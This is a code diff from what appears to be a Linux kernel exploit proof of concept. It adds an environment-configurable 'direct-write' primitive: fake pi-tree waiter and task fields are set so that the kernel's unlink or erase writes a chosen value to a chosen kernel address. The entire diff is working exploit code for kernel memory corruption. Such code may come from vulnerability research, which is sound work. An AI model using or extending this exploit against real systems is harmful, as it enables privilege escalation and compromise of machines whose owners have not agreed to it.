@@ -619,7 +619,24 @@ void prepare_ctxs(void) {
   post_ctx.memfds = calloc(sizeof(int), post_ctx.mm_cnt);
 }
 
+/* poc direct-write globals (SLIDE_DIRECT_TARGET/VALUE/SHAPE env) */
+uintptr_t pselect_custom_target;
+uintptr_t pselect_custom_value;
+int pselect_custom_shape;
+
 int prepare_skb_payload(uintptr_t base, int payload_mode) {
+  {
+    static int inited;
+    if (!inited) {
+      inited = 1;
+      const char *t = getenv("SLIDE_DIRECT_TARGET");
+      const char *v = getenv("SLIDE_DIRECT_VALUE");
+      const char *sh = getenv("SLIDE_DIRECT_SHAPE");
+      if (t && *t) pselect_custom_target = strtoull(t, NULL, 0);
+      if (v && *v) pselect_custom_value = strtoull(v, NULL, 0);
+      if (sh && *sh) pselect_custom_shape = atoi(sh);
+    }
+  }
   memset(skb_buf, 0, SKB_SEND_SIZE);
 
   int nullwake_probe = 0;
@@ -698,6 +715,28 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     task_group = SLIDE_ROOT_TASK_GROUP;
     pi_top_task = SLIDE_INIT_TASK;
     slide_w2_pi = w2_pi;
+
+    /* poc put_direct_waiter equivalent: FOPS mode + custom target turns
+     * W0's pi-tree into the direct-write primitive:
+     *   shape0: pc=VALUE, right=0, left=TARGET  (erase: *TARGET = VALUE)
+     *   shape1: pc=TARGET-8, right=VALUE, left=0 (childless unlink write) */
+    if (payload_mode == PAGE_PAYLOAD_FOPS && pselect_custom_target) {
+      if (pselect_custom_shape == 1) {
+        if (pselect_custom_target < 8) {
+          return 0;
+        }
+        write_pc = pselect_custom_target - 8;
+        write_right = pselect_custom_value;
+        write_left = 0;
+      } else {
+        write_pc = pselect_custom_value;
+        write_right = 0;
+        write_left = pselect_custom_target;
+      }
+      waiter_task = fake_task;
+      task_group = 0;
+      pi_top_task = fake_task;
+    }
     pr_info("slide payload fake=%s base=%016zx write_pc=%016zx write_left=%016zx waiter_task=%016zx\n",
             slide_fake_noowner() ? "noowner" : "full", (size_t)payload_base,
             (size_t)write_pc, (size_t)write_left, (size_t)waiter_task);
